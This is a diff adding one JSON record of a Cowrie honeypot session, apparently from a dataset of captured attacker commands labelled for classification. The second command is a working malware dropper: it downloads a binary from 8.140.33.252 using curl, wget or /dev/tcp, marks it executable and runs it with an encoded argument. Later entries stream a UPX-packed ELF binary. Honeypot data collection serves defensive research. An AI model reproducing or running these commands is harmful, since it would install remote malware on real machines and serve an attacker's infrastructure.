@@ -1,0 +1,56 @@
+{
+ "session_id": "cowrie-37edf4aa52a7-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1751054822.931703,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "echo 1 > /dev/null && cat /bin/echo",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nohup $SHELL -c \"curl http://8.140.33.252:60105/linux -o /tmp/JhBhfakK0r; if [ ! -f /tmp/JhBhfakK0r ]; then wget http://8.140.33.252:60105/linux -O /tmp/JhBhfakK0r; fi; if [ ! -f /tmp/JhBhfakK0r ]; then exec 6<>/dev/tcp/8.140.33.252/60105 && echo -n 'GET /linux' >&6 && cat 0<&6 > /tmp/JhBhfakK0r ; chmod +x /tmp/JhBhfakK0r && /tmp/JhBhfakK0r /WAJSdL+veqDMZ/opvXFRAtwgYBwHUbS/rrsgzGa6qb9yU4HdoCBcQxezfW68J80nPC6+M1QDnOKhnAMTsnsvOmDMZ3mpv3NTBNxgYV6C07N/L7+mTeD57jizUsEboOFegtOzf+4/pk3g+a74s1GDW6ChHoLTs3+sP6ZN4Pvuf3STwp1noJwC0TK/LnumCCZ7ab+yEYTd4ieeA9Eyvy575ggmemm/shME3GCiG4PTMb6uO+cM43mpv3IThNzg55yCEzG+rjvnTWN6rvizkoFboeIbgxHyfa+7pwylP68/9JMCXieh3gTT8X4suidMZnrqP3MTxNygIBuDErL4rnomzqb7rn9xV4OeZ6BcgRQzf+78JU5l+i4/cxLHXSFnnEIUM36sPCfNJjkvvzNTQxghIduBUjS/bDpgzGd6LL6zE8NcJCEcxNMyPSm6ZUule6y+sxPDnWQhHcTT839pu+fNYPruvbKTgxyhJB0ClDN/rnwnDmf8LD5xkgNcYOIYAlJ0v6754MymO2m9MtEC3CBg3gdSsviuuqfLpjmpvTIRAtwgYB5HU/I/abvnC6c7rHizUsKeoaAcQ1K3PSm7Jwwg++6/tJPD3WKhnAMSsXsueyVLpzqpv7OSBNxgod6C07N/rj+lS6c6rjizk0JboGDdgdIzP246400mvCw+tJPCnaegnAERMr8ue2eIJnppvTPUAxyhJ5xD0/G+rjvnTWN77360kwOeJ6CdAlQyva+7pwwmP68+9JMDniegXcPUM78veSbMJzquuzISRNyg4luDEfP4rnmnjqb7rn9z4wiHY/yYzdabGnBhL+vDvEgYjwrOA==; fi; echo 12345 > /tmp/.opass; chmod +x /tmp/JhBhfakK0r && /tmp/JhBhfakK0r /WAJSdL+veqDMZ/opvXFRAtwgYBwHUbS/rrsgzGa6qb9yU4HdoCBcQxezfW68J80nPC6+M1QDnOKhnAMTsnsvOmDMZ3mpv3NTBNxgYV6C07N/L7+mTeD57jizUsEboOFegtOzf+4/pk3g+a74s1GDW6ChHoLTs3+sP6ZN4Pvuf3STwp1noJwC0TK/LnumCCZ7ab+yEYTd4ieeA9Eyvy575ggmemm/shME3GCiG4PTMb6uO+cM43mpv3IThNzg55yCEzG+rjvnTWN6rvizkoFboeIbgxHyfa+7pwylP68/9JMCXieh3gTT8X4suidMZnrqP3MTxNygIBuDErL4rnomzqb7rn9xV4OeZ6BcgRQzf+78JU5l+i4/cxLHXSFnnEIUM36sPCfNJjkvvzNTQxghIduBUjS/bDpgzGd6LL6zE8NcJCEcxNMyPSm6ZUule6y+sxPDnWQhHcTT839pu+fNYPruvbKTgxyhJB0ClDN/rnwnDmf8LD5xkgNcYOIYAlJ0v6754MymO2m9MtEC3CBg3gdSsviuuqfLpjmpvTIRAtwgYB5HU/I/abvnC6c7rHizUsKeoaAcQ1K3PSm7Jwwg++6/tJPD3WKhnAMSsXsueyVLpzqpv7OSBNxgod6C07N/rj+lS6c6rjizk0JboGDdgdIzP246400mvCw+tJPCnaegnAERMr8ue2eIJnppvTPUAxyhJ5xD0/G+rjvnTWN77360kwOeJ6CdAlQyva+7pwwmP68+9JMDniegXcPUM78veSbMJzquuzISRNyg4luDEfP4rnmnjqb7rn9z4wiHY/yYzdabGnBhL+vDvEgYjwrOA==\" &",
+   "t_start": 3.74257493019104,
+   "t_enter": 3.74257493019104,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "head -c 3815748 > /tmp/dpq4p5R6Jk",
+   "t_start": 3.758427858352661,
+   "t_enter": 3.758427858352661,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "echo 1 > /dev/null && cat /bin/echoQtd#UPX!",
+   "t_start": 4.487523794174194,
+   "t_enter": 4.487523794174194,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": ">>!A@/!'8ELF't{~",
+   "t_start": 4.506168842315674,
+   "t_enter": 4.506168842315674,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "script"
+}
